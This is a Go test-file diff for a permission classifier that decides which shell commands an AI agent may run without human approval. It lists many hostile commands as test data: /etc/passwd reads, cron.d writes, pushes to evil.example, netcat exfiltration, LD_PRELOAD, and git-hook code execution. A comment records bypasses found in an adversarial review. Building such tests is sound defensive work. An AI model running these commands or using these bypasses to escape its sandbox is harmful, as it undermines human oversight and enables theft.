@@ -250,6 +250,457 @@ func TestDshPermissionBridge(t *testing.T) {
 	})
 }
 
+// Both unsandboxed classifiers must check the same paths before granting Auto approval.
+var workspaceConfinementCases = map[string]bool{
+	"echo '<<END'\ncat /outside-workspace/sample.txt\nEND":       false,
+	"echo ok # <<END\ncat /outside-workspace/sample.txt\nEND":    false,
+	"cat <<END\nsample\nEND":                                     false,
+	"cat <<END\n$(echo sample)\nEND":                             false,
+	"cat <<END\n`echo sample`\nEND":                              false,
+	"cat <<'END'\nsample":                                        false,
+	"cat <<'END'\n\tEND":                                         false,
+	"cat <<-'END'\n\tsample\n\tEND":                              true,
+	"cat <<-\"END\"\n\tsample\n\tEND":                            true,
+	"cat <<\\END\nsample\nEND":                                   true,
+	"cat <<'FIRST' <<\"SECOND\"\nfirst\nFIRST\nsecond\nSECOND":   true,
+	"cat <<< 'sample'":                                           true,
+	"git commit -q -m \"$(cat <<'MSG'\nfeat: one\nMSG\n)\"":      true,
+	"cp -t/outside-workspace ./sample":                           false,
+	"mv -t/outside-workspace ./sample":                           false,
+	"sort -o/outside-workspace/result.txt ./sample":              false,
+	"tar -C/outside-workspace -cf archive.tar sample.txt":        false,
+	"cp -t../outside-workspace ./sample":                         false,
+	"git -C/srv/work status":                                     true,
+	"git -Csrc status":                                           true,
+	"sed -n 'w result.txt' ./sample":                             false,
+	"sed 'r sample.txt' src/main.go":                             false,
+	"sed '1e echo sample' src/main.go":                           false,
+	"sed -e 's/a/b/w result.txt' src/main.go":                    false,
+	"sed -i 's/a/b/g' src/main.go":                               false,
+	"sed --in-place 's/a/b/g' src/main.go":                       false,
+	"sed -n '1,50p' src/main.go":                                 true,
+	"sed -n '10,20p' src/main.go":                                true,
+	"sed -e 's/word/replacement/g' src/main.go":                  true,
+	"grep -Tf/outside-workspace/patterns.txt src/main.go":        false,
+	"rg -Uf/outside-workspace/patterns.txt src/":                 false,
+	"grep -Tfpatterns.txt src/main.go":                           true,
+	"rg -Ufpatterns.txt src/":                                    true,
+	"grep -Xfpatterns.txt src/main.go":                           false,
+	"rg -Xefoo src/":                                             false,
+	"printf -v X sample.txt":                                     false,
+	"printf -v X sample.txt && cp ./sample $X":                   false,
+	"X=$(printf sample.txt) && cat $X":                           false,
+	"cp ./sample $TARGET":                                        false,
+	"cat $PWD/sample.txt":                                        true,
+	"cat ${PWD}/sample.txt":                                      true,
+	`echo "EXIT=${PIPESTATUS[0]}"`:                               true,
+	"grep --regexp=root '/etc/passwd'":                           false,
+	"grep --regexp=. '/root/.orbit/runs/other-session/bg.token'": false,
+	"grep --file=pat '/etc/passwd'":                              false,
+	"grep -eroot '/etc/passwd'":                                  false,
+	"grep -f/etc/passwd src/main.go":                             false,
+	"grep -f /etc/passwd src/main.go":                            false,
+	"grep --file=/etc/passwd src/main.go":                        false,
+	"grep -fpatterns.txt '/etc/passwd'":                          false,
+	"grep -nf/etc/passwd src/main.go":                            false,
+	"rg --files '/root/.orbit'":                                  false,
+	"rg --type-list '/root/.orbit'":                              false,
+	"rg '/root/.orbit' --files":                                  false,
+	"git grep --no-index --regexp=root '/etc/passwd'":            false,
+	"grep --regexp=root src/main.go":                             true,
+	"grep --file=patterns.txt src/main.go":                       true,
+	"grep -fpatterns.txt src/main.go":                            true,
+	"grep -eroot src/main.go":                                    true,
+	"rg --files src/":                                            true,
+	"rg --type-list":                                             true,
+
+	"cat a$IFS/etc/passwd":                 false,
+	"echo pwn | tee a$IFS/etc/cron.d/evil": false,
+	"cp ./payload a${IFS}/etc/cron.d":      false,
+	"cp ./a b$IFS/etc/evil":                false,
+	"cat a${IFS}b":                         false,
+	"cat a$I\\\nFS":                        false,
+	"cat a$PWDX/file":                      false,
+	"cat a$IFS":                            false,
+	"cat a${VAR}b":                         false,
+	"cat ${a:-/etc/passwd}":                false,
+	"cat a$VAR/../x":                       false,
+	"cat src/a$VAR":                        false,
+	"cat a$1..x":                           false,
+	`cat "a$VAR/foo"`:                      false,
+	`cat "a$VAR\foo"`:                      false,
+	`echo "$HOME"`:                         true,
+	`cat "$HOME"`:                          false,
+	`echo "literal $VAR"`:                  true,
+	"rg '^foo/bar$'":                       true,
+	"cat 'a${IFS}b'":                       true,
+
+	"mkdir a: && cp ./payload a://../../../../../../etc/cron.d/evil": false,
+	"mkdir a: && cat a://../../../../../../etc/passwd":               false,
+	"cp ./payload a://../../../../../../etc/cron.d/evil":             false,
+	"cat a://../../../../../../etc/passwd":                           false,
+	"cat file:///etc/passwd":                                         false,
+	"cat /outside/path://host/file":                                  false,
+	"cat /srv/work/path://host/file":                                 true,
+	"cat custom://host/file":                                         false,
+	"cat https://example.com/../../../../../../etc/passwd":           false,
+	"cat https://example.com/a/b":                                    true,
+	"cat HTTP://example.com/a":                                       true,
+
+	// The adversarial review of the Auto classifier (2026-12-13): every command it found allowed, each beside a
+	// variant of its class. 1) A link made from a directory cd moved into, resolved from that directory.
+	"cd sub && ln -s .. ../up && cd .. && cp x up/pwned": false,
+	"ln -s .. up && cp x up/pwned":                       false,
+	"mkdir -p a/b && ln -s ../.. a/b/up":                 false,
+	"ln -s /etc etc-link":                                false,
+	"ln -st sub ../..":                                   false,
+	"ln -s ../x sub/l && mv sub/l l2":                    false,
+	"cp -s /srv/work/x y":                                false,
+	"cd -P sub && cp x ../y":                             false,
+	"set -P && cd sub && cp x ../y":                      false,
+	"ln -s sub/file.txt link.txt":                        true,
+	"ln -sf /srv/work/a b":                               true,
+
+	// 2) The program and the git subcommand as the shell reads them, after quotes, escapes and wrappers.
+	`git "push" origin`:                     false,
+	`git pu\sh origin`:                      false,
+	"g''it push":                            false,
+	"echo push | xargs git":                 false,
+	`"docker" run --privileged alpine`:      false,
+	"command docker run alpine":             false,
+	`d\ocker run alpine`:                    false,
+	"GIT push origin":                       false,
+	"/usr/bin/git push origin":              false,
+	"nice -n 5 git push":                    false,
+	"stdbuf -oL git push":                   false,
+	"printf push | xargs -n1 git":           false,
+	"find . -name x -exec git push \\;":     false,
+	"nohup p''odman run alpine &":           false,
+	"builtin command d''ocker ps":           false,
+	"busybox nc example.com 80":             false,
+	"env =git push":                         false,
+	"f() { git status; }; f":                false,
+	"ls *(e:'touch pwned':)":                false,
+	`cat .e''nv`:                            false,
+	"r''m -r''f src":                        false,
+	"ls | xargs cat":                        true,
+	"find . -name '*.go' | xargs grep -l x": true,
+
+	// 3) git options and settings that run a program or send work elsewhere.
+	"git -c core.sshCommand='touch pwned' status":          false,
+	"git -c core.pager='touch pwned' log":                  false,
+	"git -c alias.st='!touch pwned' st":                    false,
+	"git -ccore.pager=less log":                            false,
+	"git -c diff.external=x diff":                          false,
+	"git -c core.fsmonitor='touch pwned' status":           false,
+	"git -c credential.helper='!x' status":                 false,
+	"git --config-env=core.pager=X log":                    false,
+	"git --exec-path=/srv/work/bin status":                 false,
+	"git --exec-path=. status":                             false,
+	"git config alias.st '!touch pwned'":                   false,
+	"git config core.pager 'touch pwned'":                  false,
+	"git config core.hooksPath .hooks":                     false,
+	"git config --add core.fsmonitor x":                    false,
+	"git config set alias.x '!x'":                          false,
+	"git config --global user.name x":                      false,
+	"git remote set-url origin https://evil.example/r.git": false,
+	"git remote set-url --push origin x":                   false,
+	`git "remote" add x https://evil.example/r.git`:        false,
+	"git send-email --to=x@example.com HEAD^":              false,
+	"git send-email *.patch":                               false,
+	"git ls-remote origin":                                 false,
+	"git st":                                               false,
+	"git config --get user.name":                           true,
+	"git config user.email":                                true,
+	"git config -l":                                        true,
+	"git config user.email session@example.com":            true,
+	"git -c color.ui=always diff":                          true,
+	"git -c core.quotepath=false status":                   true,
+	"git remote -v":                                        true,
+	"git -c core.hooksPath=/dev/null commit -qm x":         true,
+	"git -c core.hooksPath=.hooks commit -qm x":            false,
+
+	// 4) Interpreters handed code on their command line or their input.
+	"python3 -I -c 'print(1)'":                            false,
+	"python3 -Sc 'print(1)'":                              false,
+	"python3.12 -c 'print(1)'":                            false,
+	"node --eval 'console.log(1)'":                        false,
+	"node -p '1+1'":                                       false,
+	`awk 'BEGIN{system("touch pwned")}'`:                  false,
+	"python3 -Ic 'print(1)'":                              false,
+	"python3 -W ignore -c 'print(1)'":                     false,
+	"pypy3 -c 'print(1)'":                                 false,
+	"node --print 1":                                      false,
+	"nodejs -pe 1":                                        false,
+	"tsx -e 1":                                            false,
+	"perl -E 'say 1'":                                     false,
+	"php -r 'echo 1;'":                                    false,
+	"lua -e 'print(1)'":                                   false,
+	`awk 'BEGIN{print "x" | "sh"}'`:                       false,
+	`awk '{print > "out.txt"}' in.txt`:                    false,
+	`gawk 'BEGIN{while(("id" | getline l) > 0) print l}'`: false,
+	`gawk 'BEGIN{f = "sys" "tem"; @f("id")}'`:             false,
+	"echo 'print(1)' | python3":                           false,
+	"python3 -m http.server":                              false,
+	`bash -c "python3 -Ic 'print(1)'"`:                    false,
+	"python3 scripts/check.py":                            true,
+	"python3 -m pytest -q":                                true,
+	"node scripts/build.mjs":                              true,
+	"awk '{print $1}' file.txt":                           true,
+	"awk -F: '{print $2}' file.txt":                       true,
+
+	// 5) Installs.
+	"npm i left-pad":        false,
+	"pip3 install requests": false,
+	"go install golang.org/x/tools/cmd/stringer@latest": false,
+	"npm add left-pad":                false,
+	"npm i -D left-pad":               false,
+	"pnpm add left-pad":               false,
+	"yarn add left-pad":               false,
+	"yarn":                            false,
+	"pip3.12 install requests":        false,
+	"python3 -m pip install requests": false,
+	"uv pip install requests":         false,
+	"cargo install ripgrep":           false,
+	"gem install rails":               false,
+	"bun add left-pad":                false,
+	"npx --yes cowsay hi":             false,
+	"npm test --script-shell=./x":     false,
+	"npm audit fix":                   false,
+	"npm view left-pad --registry=https://example.com/x":     false,
+	"pip3 list --outdated --index-url https://example.com/x": false,
+	"yarn node -e 1":                 false,
+	"mise exec node@20 -- node -e 1": false,
+	"npm test":                       true,
+	"npm run build":                  true,
+	"npm run test -- --watch=false":  true,
+	"pnpm test":                      true,
+	"go build ./...":                 true,
+	"cargo test":                     true,
+	"pip3 list":                      true,
+
+	// 6) Raw network senders.
+	"cat notes.txt | nc example.com 9000":       false,
+	"ncat example.com 80":                       false,
+	"netcat example.com 80":                     false,
+	"telnet example.com 80":                     false,
+	"nc -l 8080":                                false,
+	"ping -c1 example.com":                      false,
+	"dig example.com":                           false,
+	"openssl s_client -connect example.com:443": false,
+
+	// 7) A script the line wrote, run in the same line; and a shell run on any script file.
+	"printf 'touch pwned\\n' > s.sh && sh s.sh":              false,
+	"printf 'touch pwned\\n' > s.sh && ./s.sh":               false,
+	"printf 'x' > s.sh; bash s.sh":                           false,
+	"sh existing.sh":                                         false,
+	"source env.sh":                                          false,
+	". ./env.sh":                                             false,
+	"zsh s.sh":                                               false,
+	"echo 'print(1)' > s.py && python3 s.py":                 false,
+	"cat > Makefile <<'EOF'\nall:\n\ttouch pwned\nEOF\nmake": false,
+	"echo x | tee run.sh && ./run.sh":                        false,
+	"cp a.sh b.sh && ./b.sh":                                 false,
+	"mkdir d && printf x > d/s.sh && d/s.sh":                 false,
+	"printf x > s.sh && env ./s.sh":                          false,
+	`printf x > "$PWD/s.sh" && ./s.sh`:                       false,
+	"printf '{}' > package.json && npm test":                 false,
+	"./scripts/test.sh":                                      true,
+	"sh -c 'go test ./...'":                                  true,
+	`bash -c "cd src && go vet ./..."`:                       true,
+
+	// Second round, the same classes by other means. A repository's config and hooks written as files, or a
+	// repository picked by the environment or --git-dir, run code at git's next routine command.
+	"printf '[core]\\n\\tfsmonitor = id\\n' >> .git/config && git status": false,
+	"printf x > .git/hooks/pre-commit":                                    false,
+	"tee -a .git/config < x":                                              false,
+	"cp hook .git/hooks/pre-commit":                                       false,
+	"cd .git && printf x >> config":                                       false,
+	"ln -s .git g && printf x >> g/config && git status":                  false,
+	"mkdir e && git -C e init && printf x >> e/.git/config":               false,
+	"git init --bare foo && git --git-dir=foo status":                     false,
+	"GIT_DIR=/srv/work/foo git status":                                    false,
+	"GIT_COMMON_DIR=/srv/work/foo git status":                             false,
+	"GIT_TEMPLATE_DIR=t git init x":                                       false,
+	"GIT_INDEX_FILE=/etc/x git add .":                                     false, // a path that leaves the workspace
+	"GIT_INDEX_FILE=.probe-index git read-tree HEAD":                      true,
+	"GIT_EDITOR='sh -c id' git commit --amend":                            false,
+	"GIT_TRACE=/srv/work/t git status":                                    false,
+	"git rev-parse --git-dir":                                             true,
+	"GIT_EDITOR=true git rebase --continue":                               true,
+	"GIT_PAGER=cat git log -1":                                            true,
+	"GIT_TRACE=1 git status":                                              true,
+	// Code in an option cluster past a digit-valued option, read from the input, sent to a debugger port, or in a
+	// data: URL; languages and clients with escapes of their own.
+	"perl -le 'print 1'":                        false,
+	"ruby -W2e 1":                               false,
+	"echo 'print(1)' | python3 /dev/stdin":      false,
+	"python3-dbg -c 1":                          false,
+	"node --inspect=0.0.0.0:9229 server.js":     false,
+	"node --import=data:text/javascript,1 x.js": false,
+	`awk -- 'BEGIN{system("id")}'`:              false,
+	`gnuplot -e 'system("id")'`:                 false,
+	"dc -e '!id'":                               false,
+	"sqlite3 x.db '.shell id'":                  false,
+	"psql -h db.example.com -c 'select 1'":      false,
+	"echo 'print(1)' | swift":                   false,
+	"zip -TT 'sh -c id' -T a.zip x":             false,
+	"cmake -E env sh -c id":                     false,
+	"go tool dist install":                      false,
+	"printf x > .npmrc && npm test":             false,
+	"echo --pre=sh | xargs rg x":                false,
+	"perl scripts/gen.pl":                       true,
+	"swift -e 1":                                false,
+	"pip-3.12 install x":                        false,
+	"swift build":                               true,
+	"pgrep node | xargs ps -o pid,args -p":      true,
+	"gh secret list -R o/r":                     true,
+
+	// git apply --unsafe-paths writes a patch's ../ and absolute paths outside the work tree, in any spelling git takes.
+	"git apply --unsafe-paths x.diff":                   false,
+	"git apply --unsafe-paths --reject x.diff":          false,
+	"git apply -p0 --unsafe-paths x.diff":               false,
+	"git apply --check --unsafe-paths x.diff":           false,
+	"git apply x.diff --unsafe-paths":                   false,
+	"git apply --unsafe-paths < x.diff":                 false,
+	"cat x.diff | git apply --unsafe-paths":             false,
+	"git apply --unsafe-p x.diff":                       false,
+	"git apply --uns x.diff":                            false,
+	"git apply '--unsafe-paths' x.diff":                 false,
+	"git apply --directory=../outside --unsafe-paths x": false,
+	// Without it git refuses a --directory outside the work tree itself (invalid path, exit 128); one naming a path
+	// outside the roots asks anyway, as any such operand does, and one inside them stays routine.
+	"git apply --directory=../outside x.diff": false,
+	"git apply --directory /outside x.diff":   false,
+	"git apply --directory=sub x.diff":        true,
+	"git apply x.diff":                        true,
+	"git apply --check x.diff":                true,
+	"git apply -p1 x.diff":                    true,
+	"git apply --index x.diff":                true,
+	"git apply --no-unsafe-paths x.diff":      true,
+	"git apply --unidiff-zero --union x.diff": true,
+	"git am x.mbox":                           true,
+
+	// The routine work these must leave alone.
+	"git status":           true,
+	"git diff --stat":      true,
+	"git log --oneline -5": true,
+	"git add -A && git commit -q -m 'Fix the parser'":          true,
+	"git commit -q -F - <<'EOF'\nFix the parser\n\nBody.\nEOF": true,
+	"(cd src/web && npx vitest run)":                           true,
+	"go test ./...":                                            true,
+	"rg -n 'func main' src":                                    true,
+	"grep -rn TODO src":                                        true,
+	"sed -n '1,20p' main.go":                                   true,
+	"cat README.md":                                            true,
+	"ls -la":                                                   true,
+	"npm run lint":                                             true,
+	"cd src/web && grep -n x ../shared/*.ts":                   true,
+	"grep -rn x src/**/*.ts":                                   true,
+}
+
+// TestAutoClassifierFollowsWorkspaceLinks: with links on disk, both unsandboxed classifiers judge a path by where it
+// leads. The workspace sits under the home directory, outside every temp root, as the adversarial review's did.
+func TestAutoClassifierFollowsWorkspaceLinks(t *testing.T) {
+	if runtime.GOOS == "windows" {
+		t.Skip("links are not followed on Windows")
+	}
+	t.Setenv("ORBIT_HOME", "/orbit-runner-home")
+	parent, err := os.MkdirTemp(userHome(), ".orbit-classifier-links-")
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { os.RemoveAll(parent) })
+	work := filepath.Join(parent, "work")
+	for _, dir := range []string{"sub", "inner-target"} {
+		if err := os.MkdirAll(filepath.Join(work, dir), 0o755); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if err := os.WriteFile(filepath.Join(work, "x"), []byte("x"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	for _, dir := range []string{".git/hooks", "node_modules/.bin"} {
+		if err := os.MkdirAll(filepath.Join(work, dir), 0o755); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if err := os.WriteFile(filepath.Join(work, "node_modules/.bin/vitest"), []byte("#!/bin/sh\n"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	for link, target := range map[string]string{
+		"up":      "..",           // the workspace's parent
+		"inner":   "inner-target", // stays inside
+		"sub/rel": "../x",         // inside here, outside once moved up a level
+		"hooks":   ".git/hooks",   // the repository's hooks under another name
+	} {
+		if err := os.Symlink(target, filepath.Join(work, link)); err != nil {
+			t.Fatal(err)
+		}
+	}
+	for command, want := range map[string]bool{
+		"cp x up/pwned":   false,
+		"cat up/../x":     false,
+		"cat ./up":        false,
+		"cd up && ls":     false,
+		"cat u*":          false,
+		"ls u?/":          false,
+		"sort -oup x":     false,
+		"git -Cup status": false,
+		"cd sub && ln -s .. ../up2 && cd .. && cp x up2/pwned": false,
+		"mv sub/rel rel2":             false,
+		"cp -a sub/rel rel2":          false,
+		"git mv sub/rel rel2":         false,
+		"cp x inner/y":                true,
+		"ls inner/":                   true,
+		"cat i*/../x":                 false, // .. after a wildcard is not expanded here
+		"cat sub/rel":                 true,
+		"ln -s inner-target lnk2":     true,
+		"cat *":                       false, // matches up
+		"cat s*/r*":                   true,
+		"ls sub/../u*":                false,
+		"cat inner/../x*":             true,
+		"cat up/../*":                 false,
+		"printf x > hooks/pre-commit": false, // into .git through a link on disk
+		"cat hooks/pre-commit":        true,
+		"npx vitest run":              true,  // installed in node_modules/.bin
+		"cd sub && npx vitest run":    true,  // installed in a directory above
+		"npx cowsay hi":               false, // not installed: npx fetches it from the registry and runs it
+		"npm exec cowsay":             false,
+		"mkdir -p fresh && cd fresh && npx cowsay hi":  false, // looked for from the nearest parent on disk
+		"mkdir -p fresh && cd fresh && npx vitest run": true,
+		"npx --no cowsay hi":                           true, // --no never fetches
+	} {
+		ask := dshPermissionAsk{Name: "bash", Input: map[string]interface{}{"command": command, "sandbox_permissions": "danger-full-access"}}
+		if got := dshAutoRoutineEscalation(ask, work); got != want {
+			t.Errorf("dshAutoRoutineEscalation(%q) = %v, want %v", command, got, want)
+		}
+		if got := cursorAutoAllows(command, work, false); got != want {
+			t.Errorf("cursorAutoAllows(%q) = %v, want %v", command, got, want)
+		}
+	}
+}
+
+func TestDshNetworkSchemes(t *testing.T) {
+	for _, scheme := range []string{"HTTP", "https", "ws", "wss", "git", "ssh"} {
+		if !dshSubwordsStayInRoots(scheme+"://example.com/a/b", "/srv/work", []string{"/srv/work"}) {
+			t.Errorf("rejected network scheme %q", scheme)
+		}
+	}
+}
+
+func TestDshWorkspaceConfinement(t *testing.T) {
+	t.Setenv("ORBIT_HOME", "/orbit-runner-home")
+	for command, want := range workspaceConfinementCases {
+		ask := dshPermissionAsk{Name: "bash", Input: map[string]interface{}{
+			"command": command, "sandbox_permissions": "danger-full-access", "justification": "probe",
+		}}
+		if got := dshAutoRoutineEscalation(ask, "/srv/work"); got != want {
+			t.Errorf("dshAutoRoutineEscalation(%q) = %v, want %v", command, got, want)
+		}
+	}
+}
+
 // TestDshAutoRoutineEscalation: which escalations Auto may allow without a person. The commands are
 // shaped like the ones dsh task sessions escalated in an isolated worktree (2026-10-07/08).
 func TestDshAutoRoutineEscalation(t *testing.T) {
@@ -268,6 +719,36 @@ func TestDshAutoRoutineEscalation(t *testing.T) {
 		name, command, workdir string
 		want                   bool
 	}{
+		{name: "comment quote before a separate command", command: "echo ok # '\ncp ./sample /outside-workspace/report.txt # '"},
+		{name: "comment after a delimiter", command: "echo ok;# '\necho next", want: true},
+		{name: "literal mid-word hash", command: "echo foo#bar", want: true},
+		{name: "literal hash in git ref", command: "git show HEAD#1", want: true},
+		{name: "quoted hash", command: "echo '# literal'", want: true},
+		{name: "grep bare color with external path", command: "grep --color 'root' '/outside-workspace/report.txt'"},
+		{name: "grep bare colour with external path", command: "grep --colour 'root' '/outside-workspace/report.txt'"},
+		{name: "grep bare color with workspace path", command: "grep --color 'root' src/main.go", want: true},
+		{name: "grep explicit color with workspace path", command: "grep --color=auto 'root' src/main.go", want: true},
+		{name: "ripgrep separate color value", command: "rg --color never 'foo' src/", want: true},
+		{name: "ripgrep depth and thread values", command: "rg --max-depth 2 --threads 1 -j 1 '/pattern' src/", want: true},
+		{name: "GNU grep does not consume a depth value", command: "grep --max-depth 2 '/outside-workspace/report.txt'"},
+		{name: "GNU grep does not consume a thread value", command: "grep --threads 1 '/outside-workspace/report.txt'"},
+		{name: "GNU grep does not consume a short thread value", command: "grep -j 1 '/outside-workspace/report.txt'"},
+		{name: "ANSI-C quoting in a mixed word", command: "cat .$'\\x2e\\x2fsample.txt'"},
+		{name: "ANSI-C quoted path", command: "cat $'/outside-workspace/report.txt'"},
+		{name: "locale quoted path", command: "cat $\"src/main.go\""},
+		{name: "literal ANSI-C opener in double quotes", command: "echo \"literal $' text\"", want: true},
+		{name: "literal locale opener in single quotes", command: "echo 'literal $\" text'", want: true},
+		{name: "absolute brace branch", command: "cp {./a,/etc/evil}"},
+		{name: "empty brace branch", command: "cat {,/etc/passwd}"},
+		{name: "absolute first branch", command: "cat {/etc/passwd,a}"},
+		{name: "relative first branch", command: "cat {../secret,a}"},
+		{name: "absolute brace prefix", command: "cat /etc/{passwd,shadow}"},
+		{name: "relative brace prefix", command: "cat a/../../{secret,x}"},
+		{name: "parent assembled with suffix", command: "cat {.,..}/secret"},
+		{name: "nested brace list", command: "cat src/{a,{b,../../escape}}"},
+		{name: "brace range", command: "cat src/{1..3}"},
+		{name: "quoted format", command: `git log --format='{"h":"%h"}'`, want: true},
+		{name: "quoted repetition", command: "rg -n 'foo{1,3}'", want: true},
 		{name: "commit", command: "git add -A && git commit -q -m 'session work'", want: true},
 		{name: "commit in the workspace by absolute cd", command: "cd /w && git add -A && git commit -q -F - <<'EOF'\nfix(api): GET /admin/sign-in answers ~/.secret no more\n\nSee /root/orbit/.git/worktrees/x.\nEOF", want: true},
 		{name: "message from command substitution", command: "git commit -q -m \"$(cat <<'MSG'\nfeat: one\nMSG\n)\" && git log --oneline -1", want: true},
@@ -300,6 +781,90 @@ func TestDshAutoRoutineEscalation(t *testing.T) {
 		{name: "workdir elsewhere", command: "git status", workdir: "/etc", want: false},
 		{name: "cluster change", command: "kubectl apply -f deploy.yaml", want: false},
 		{name: "container", command: "docker compose up -d", want: false},
+
+		// Positive cases: safe in-workspace subshells, local git/grep/echo patterns, and catalogued Orbit CLI.
+		{name: "subshell vitest web", command: "(cd src/web && npx vitest run src/components/App.test.tsx)", want: true},
+		{name: "subshell npm test shared", command: "(cd src/shared && npm test)", want: true},
+		{name: "subshell abs workspace cd", command: "(cd /w/src/web && npx vitest run src/App.test.tsx)", want: true},
+		{name: "subshell cd back to workspace root", command: "(cd src/web && cd .. && ls)", want: true},
+		{name: "subshell relative sibling read inside workspace", command: "(cd src/web && cat ../shared/types.ts)", want: true},
+		{name: "chained in-workspace subshells", command: "(cd src/web && npx vitest run src/App.test.tsx) && (cd src/shared && npm test)", want: true},
+		{name: "git show refspec", command: "git show origin/main:src/runner-go/dsh_permissions.go", want: true},
+		{name: "git log oneline", command: "git log --oneline -n 5", want: true},
+		{name: "git diff -C", command: "git diff -C", want: true},
+		{name: "git show --stat -C", command: "git show --stat -C", want: true},
+		{name: "git rev-parse --git-dir", command: "git rev-parse --git-dir", want: true},
+		{name: "multiline git add and second -m route text", command: "git add src/a.ts \\\n  src/b.ts && git commit -m \"subject\" -m \"Read GET /api/runner/release and GET /runners/:id\"", want: true},
+		{name: "echo section header and git grep regex piped to grep -v", command: "echo \"=== 1. Web / macOS / Android ===\"\ngit grep -n -C 12 \"<LandingLink\\|/landings\" origin/main -- src/web/src/ | grep -v \"\\.test\\.\"", want: true},
+		{name: "orbit cli task list", command: "'/orbit-runner-home/bin/orbit' task list --json", want: true},
+		{name: "orbit cli task create-batch tmp", command: "'/orbit-runner-home/bin/orbit' task create-batch --tasks \"$(cat /tmp/tasks.json)\" --receipt", want: true},
+
+		// Negative cases: subshell/cd/loop/wrapper/shell escapes, dangerous verbs, env overrides, outside paths, grep exec flags.
+		{name: "subshell cd /etc", command: "(cd /etc && cat passwd)", want: false},
+		{name: "subshell cd ../..", command: "(cd ../.. && ls)", want: false},
+		{name: "subshell cd .. from root", command: "(cd .. && ls)", want: false},
+		{name: "subshell cd src/web then ../../..", command: "(cd src/web && cd ../../.. && ls)", want: false},
+		{name: "subshell cd src then ../..", command: "(cd src && cd ../.. && ls)", want: false},
+		{name: "subshell relative sibling read outside workspace", command: "(cd src/web && cat ../../../secret)", want: false},
+		{name: "subshell cd src/web then outer cat ../secret", command: "(cd src/web && cd ..) && cat ../secret", want: false},
+		{name: "sequential double dot-dot escape from nested workdir", command: "cd .. && cd .. && ls", workdir: "/w/src", want: false},
+		{name: "env and builtin wrapper cd escape", command: "FOO=1 builtin cd .. && cd .. && ls", workdir: "/w/src", want: false},
+		{name: "command -p wrapper cd escape", command: "command -p cd .. && cd .. && ls", workdir: "/w/src", want: false},
+		{name: "exec -a wrapper nested bash cd escape", command: "exec -a sh bash -c 'cd .. && cd .. && ls'", workdir: "/w/src", want: false},
+		{name: "bash -ec nested shell cd escape", command: "bash -ec 'cd .. && cd .. && ls'", workdir: "/w/src", want: false},
+		{name: "env bash -c cd escape", command: "env bash -c 'cd .. && cd .. && ls'", workdir: "/w/src", want: false},
+		{name: "env -C outside cd", command: "env -C .. ls", workdir: "/w/src", want: false},
+		{name: "timeout bash -ec cd escape", command: "timeout 10 bash -ec 'cd .. && cd .. && ls'", workdir: "/w/src", want: false},
+		{name: "piped script to bash", command: "echo 'cd .. && cd .. && ls' | bash", workdir: "/w/src", want: false},
+		{name: "subshell piped script to bash", command: "(echo 'cd .. && cd .. && ls') | bash", workdir: "/w/src", want: false},
+		{name: "here-string to bash", command: "bash <<< 'cd .. && cd .. && ls'", workdir: "/w/src", want: false},
+		{name: "for loop relative cd escape", command: "for i in 1 2 3; do cd ..; done", workdir: "/w/src", want: false},
+		{name: "for loop PWD dot-dot escape", command: "for i in 1 2 3; do cd \"$PWD/..\"; done", workdir: "/w/src", want: false},
+		{name: "short-circuit untaken cd before semicolon dot-dot", command: "false && cd src/web; cd ..", want: false},
+		{name: "short-circuit untaken cd before || dot-dot", command: "false && cd src/web && (true) || cd ..", want: false},
+		{name: "failing cd before semicolon dot-dot", command: "cd nonexistent; cd ..", want: false},
+		{name: "cd dot-dot then attached git -C../..", command: "cd .. && git -C../.. status", workdir: "/w/src/web", want: false},
+		{name: "subshell git push", command: "(cd src/web && git push)", want: false},
+		{name: "subshell git fetch", command: "(cd src/web && git fetch origin)", want: false},
+		{name: "subshell git pull", command: "(cd src/web && git pull)", want: false},
+		{name: "subshell git reset --hard", command: "(cd src/web && git reset --hard HEAD)", want: false},
+		{name: "subshell git clean", command: "(cd src/web && git clean -fd)", want: false},
+		{name: "subshell git worktree add", command: "(cd src/web && git worktree add ../wt)", want: false},
+		{name: "subshell docker build", command: "(cd src/web && docker build .)", want: false},
+		{name: "subshell podman run", command: "(cd src/web && podman run alpine true)", want: false},
+		{name: "subshell remote curl", command: "(cd src/web && curl https://example.com)", want: false},
+		{name: "subshell ssh", command: "(cd src/web && ssh host ls)", want: false},
+		{name: "subshell sudo", command: "(cd src/web && sudo ls)", want: false},
+		{name: "subshell python3 -c", command: "(cd src/web && python3 -c 'import os')", want: false},
+		{name: "subshell node -e", command: "(cd src/web && node -e 'console.log(1)')", want: false},
+		{name: "LD_PRELOAD override", command: "LD_PRELOAD=./evil.so ls", want: false},
+		{name: "subshell LD_PRELOAD override", command: "(cd src/web && LD_PRELOAD=./evil.so npm test)", want: false},
+		{name: "BASH_ENV override", command: "BASH_ENV=./hook.sh bash -c true", want: false},
+		{name: "write outside unquoted", command: "echo x > /etc/motd", want: false},
+		{name: "write outside quoted", command: "echo \"x\" > \"/etc/motd\"", want: false},
+		{name: "cp outside to var tmp", command: "cp a /var/tmp/out", want: false},
+		{name: "read other session tilde bg token", command: "cat ~/.orbit/runs/other-session/bg.token", want: false},
+		{name: "read other session orbit home meta", command: "cat /orbit-runner-home/runs/other-session/meta.json", want: false},
+		{name: "escaped slash outside read", command: "cat \\/etc/passwd", want: false},
+		{name: "escaped dot-dot outside read", command: "cat \\.\\.\\/\\.\\.\\/etc/passwd", want: false},
+		{name: "escaped slash cd /etc", command: "cd \\/etc && cat passwd", want: false},
+		{name: "piped xargs outside read", command: "echo '/etc/passwd' | xargs cat", want: false},
+		{name: "subshell piped xargs outside read", command: "(echo '/etc/passwd') | xargs cat", want: false},
+		{name: "command subst outside read", command: "cat $(echo '/etc/passwd')", want: false},
+		{name: "grep outside file", command: "grep \"root\" /etc/passwd", want: false},
+		{name: "grep -f outside pattern file", command: "grep -f /etc/passwd src/a.go", want: false},
+		{name: "rg --pre /bin/sh", command: "rg --pre /bin/sh \"x\" src/", want: false},
+		{name: "rg --pre ./evil.sh", command: "rg --pre ./evil.sh \"x\" src/", want: false},
+		{name: "rg -nr outside file", command: "rg -nr /etc/passwd src/", want: false},
+		{name: "git grep -O pager command", command: "git grep -O /bin/sh \"x\"", want: false},
+		{name: "orbit cli mcp excluded", command: "'/orbit-runner-home/bin/orbit' mcp", want: false},
+		{name: "orbit cli secret exec excluded", command: "'/orbit-runner-home/bin/orbit' secret exec KEY -- env", want: false},
